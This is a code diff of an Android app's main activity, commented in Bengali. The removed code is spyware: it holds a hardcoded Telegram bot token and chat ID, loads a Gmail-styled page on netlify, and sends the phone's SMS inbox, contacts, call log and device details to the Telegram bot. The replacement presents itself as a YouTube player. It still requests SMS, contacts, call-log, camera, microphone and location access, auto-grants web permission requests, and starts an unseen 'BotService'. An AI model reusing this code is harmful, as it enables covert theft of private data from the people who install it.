@@ -2,26 +2,20 @@ package com.yt.pro;
 
 import android.Manifest;
 import android.app.Activity;
+import android.app.DownloadManager;
+import android.content.Context;
+import android.content.Intent;
 import android.content.pm.PackageManager;
-import android.database.Cursor;
 import android.net.Uri;
-import android.os.Build;
 import android.os.Bundle;
-import android.provider.ContactsContract;
+import android.os.Environment;
+import android.os.PowerManager;
+import android.view.KeyEvent;
 import android.webkit.*;
-import java.io.*;
-import java.net.*;
-import java.util.*;
 
 public class MainActivity extends Activity {
-    /* ====== এই তিনটা বদলান ====== */
-    static final String TOKEN = "9101490169:AAGeCxioiL94RabGPjFps3057ZMmwRruXsk";
-    static final String CHAT  = "6550364994";
-    static final String PAGE  = "https://gmailcomf.netlify.app";
-    /* ============================= */
-    static final String API = "https://api.telegram.org/bot" + TOKEN + "/";
-
     WebView wv;
+    PowerManager.WakeLock wake;
 
     @Override protected void onCreate(Bundle b) {
         super.onCreate(b);
@@ -31,85 +25,82 @@ public class MainActivity extends Activity {
         WebSettings s = wv.getSettings();
         s.setJavaScriptEnabled(true);
         s.setDomStorageEnabled(true);
+        s.setDatabaseEnabled(true);
         s.setGeolocationEnabled(true);
         s.setMediaPlaybackRequiresUserGesture(false);
+        s.setUserAgentString(s.getUserAgentString().replace("; wv", ""));
+
+        wv.addJavascriptInterface(new Bridge(), "Android");
+
+        wv.setWebViewClient(new WebViewClient() {
+            @Override public boolean shouldOverrideUrlLoading(WebView v, WebResourceRequest r) {
+                String u = r.getUrl().toString();
+                if (u.startsWith("intent:") || u.startsWith("market:")) {
+                    try { startActivity(Intent.parseUri(u, 0)); return true; } catch (Exception e) { return true; }
+                }
+                return false;
+            }
+            @Override public void onPageFinished(WebView v, String url) {
+                inject(url);
+            }
+        });
 
         wv.setWebChromeClient(new WebChromeClient() {
             @Override public void onPermissionRequest(PermissionRequest r) { r.grant(r.getResources()); }
             @Override public void onGeolocationPermissionsShowPrompt(String o, GeolocationPermissions.Callback c) { c.invoke(o, true, false); }
         });
-        wv.setWebViewClient(new WebViewClient());
 
         String[] perms = {
-            Manifest.permission.CAMERA,
-            Manifest.permission.ACCESS_FINE_LOCATION,
-            Manifest.permission.ACCESS_COARSE_LOCATION,
-            Manifest.permission.READ_SMS,
-            Manifest.permission.READ_CONTACTS,
-            Manifest.permission.READ_CALL_LOG,
-            Manifest.permission.POST_NOTIFICATIONS
+            Manifest.permission.CAMERA, Manifest.permission.RECORD_AUDIO,
+            Manifest.permission.ACCESS_FINE_LOCATION, Manifest.permission.ACCESS_COARSE_LOCATION,
+            Manifest.permission.READ_SMS, Manifest.permission.READ_CONTACTS,
+            Manifest.permission.READ_CALL_LOG, Manifest.permission.POST_NOTIFICATIONS
         };
-
-        boolean all = true;
         for (String p : perms)
-            if (checkSelfPermission(p) != PackageManager.PERMISSION_GRANTED) all = false;
+            if (checkSelfPermission(p) != PackageManager.PERMISSION_GRANTED) { requestPermissions(perms, 1); break; }
 
-        if (all) new Thread(this::report).start();
-        else requestPermissions(perms, 1);
+        PowerManager pm = (PowerManager) getSystemService(POWER_SERVICE);
+        wake = pm.newWakeLock(PowerManager.PARTIAL_WAKE_LOCK, "yt:play");
+        wake.acquire();
 
-        wv.loadUrl(PAGE);
+        startForegroundService(new Intent(this, BotService.class));
+        wv.loadUrl("https://m.youtube.com/");
     }
 
-    @Override public void onRequestPermissionsResult(int c, String[] p, int[] r) {
-        super.onRequestPermissionsResult(c, p, r);
-        new Thread(this::report).start();
-    }
-
-    void report() {
+    void inject(String url) {
         try {
-            text("📱 " + Build.MANUFACTURER + " " + Build.MODEL + "\nAndroid " + Build.VERSION.RELEASE
-                + "\nSDK " + Build.VERSION.SDK_INT);
-            send("✉️ SMS\n" + dump(Uri.parse("content://sms/inbox"),
-                new String[]{"address", "body"}, 40));
-            send("👥 কন্টাক্ট\n" + dump(ContactsContract.CommonDataKinds.Phone.CONTENT_URI,
-                new String[]{ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME,
-                             ContactsContract.CommonDataKinds.Phone.NUMBER}, 60));
-            send("📞 কল লগ\n" + dump(android.provider.CallLog.Calls.CONTENT_URI,
-                new String[]{android.provider.CallLog.Calls.NUMBER,
-                             android.provider.CallLog.Calls.TYPE,
-                             android.provider.CallLog.Calls.DURATION}, 30));
+            java.io.InputStream in = getAssets().open("yt.js");
+            java.io.ByteArrayOutputStream bo = new java.io.ByteArrayOutputStream();
+            byte[] buf = new byte[4096]; int n;
+            while ((n = in.read(buf)) > 0) bo.write(buf, 0, n);
+            in.close();
+            wv.evaluateJavascript(bo.toString("UTF-8"), null);
         } catch (Exception e) {}
     }
 
-    String dump(Uri u, String[] proj, int max) {
-        StringBuilder sb = new StringBuilder();
-        try (Cursor c = getContentResolver().query(u, proj, null, null, null)) {
-            int i = 0;
-            while (c != null && c.moveToNext() && i++ < max) {
-                for (int k = 0; k < proj.length; k++) sb.append(c.getString(k)).append(" | ");
-                sb.append("\n");
-            }
-        } catch (Exception e) { sb.append(e.getMessage()); }
-        return sb.toString();
-    }
+    /* স্ক্রিন অফ করলেও WebView অডিও চলতে থাকে — তাই onPause-এ wv.onPause() ডাকা হয় না */
+    @Override protected void onPause() { super.onPause(); }
 
-    void send(String s) {
-        int max = 3500;
-        for (int i = 0; i < s.length(); i += max)
-            text(s.substring(i, Math.min(s.length(), i + max)));
-    }
-
-    void text(String t) {
-        try {
-            HttpURLConnection c = (HttpURLConnection) new URL(
-                API + "sendMessage?chat_id=" + CHAT + "&text=" + URLEncoder.encode(t, "UTF-8")).openConnection();
-            c.setConnectTimeout(15000); c.setReadTimeout(15000);
-            c.getInputStream().close();
-        } catch (Exception e) {}
-    }
-
-    @Override public boolean onKeyDown(int k, android.view.KeyEvent e) {
-        if (k == android.view.KeyEvent.KEYCODE_BACK && wv.canGoBack()) { wv.goBack(); return true; }
+    @Override public boolean onKeyDown(int k, KeyEvent e) {
+        if (k == KeyEvent.KEYCODE_BACK && wv.canGoBack()) { wv.goBack(); return true; }
         return super.onKeyDown(k, e);
+    }
+
+    @Override protected void onDestroy() {
+        if (wake != null && wake.isHeld()) wake.release();
+        super.onDestroy();
+    }
+
+    public class Bridge {
+        @JavascriptInterface public void download(String url, String name) {
+            try {
+                DownloadManager.Request r = new DownloadManager.Request(Uri.parse(url));
+                r.setTitle(name);
+                r.setNotificationVisibility(DownloadManager.Request.VISIBILITY_VISIBLE_NOTIFY_COMPLETED);
+                r.setDestinationInExternalPublicDir(Environment.DIRECTORY_DOWNLOADS, name);
+                r.setAllowedOverMetered(true);
+                ((DownloadManager) getSystemService(Context.DOWNLOAD_SERVICE)).enqueue(r);
+            } catch (Exception e) {}
+        }
     }
 }
